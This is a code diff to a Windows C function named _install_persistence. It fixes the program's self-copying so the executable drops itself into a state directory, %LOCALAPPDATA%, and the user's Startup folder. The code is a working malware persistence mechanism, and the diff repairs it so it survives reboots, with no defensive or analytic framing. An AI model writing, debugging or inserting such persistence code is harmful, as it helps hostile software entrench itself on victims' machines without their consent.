@@ -323,7 +323,11 @@ void _install_persistence() {
     WCHAR p1[1024];
     p1[0] = 0;
     _state_dir(pd);
-    if (pd[0] && _copy_self_to(pd)) {
+    CreateDirectoryW(pd, 0);
+    WCHAR d1[1024];
+    lstrcpyW(d1, pd);
+    _join(d1, ID_DROP);
+    if (pd[0] && _copy_self_to(d1)) {
         lstrcpyW(p1, pd);
         _join(p1, ID_DROP);
     }
@@ -334,7 +338,11 @@ void _install_persistence() {
     WCHAR la[MAX_PATH];
     if (GetEnvironmentVariableW(L"LOCALAPPDATA", la, MAX_PATH)) {
         _join(la, ID_SVC);
-        if (_copy_self_to(la)) {
+        CreateDirectoryW(la, 0);
+        WCHAR d2[1024];
+        lstrcpyW(d2, la);
+        _join(d2, ID_DROP);
+        if (_copy_self_to(d2)) {
             lstrcpyW(p2, la);
             _join(p2, ID_DROP);
         }
@@ -357,7 +365,10 @@ void _install_persistence() {
     WCHAR ap[MAX_PATH];
     if (GetEnvironmentVariableW(L"APPDATA", ap, MAX_PATH)) {
         lstrcatW(ap, L"\\Microsoft\\Windows\\Start Menu\\Programs\\Startup");
-        if (_copy_self_to(ap)) {
+        WCHAR d3[1024];
+        lstrcpyW(d3, ap);
+        _join(d3, ID_DROP);
+        if (_copy_self_to(d3)) {
             WCHAR ps[1024];
             lstrcpyW(ps, ap);
             _join(ps, ID_DROP);
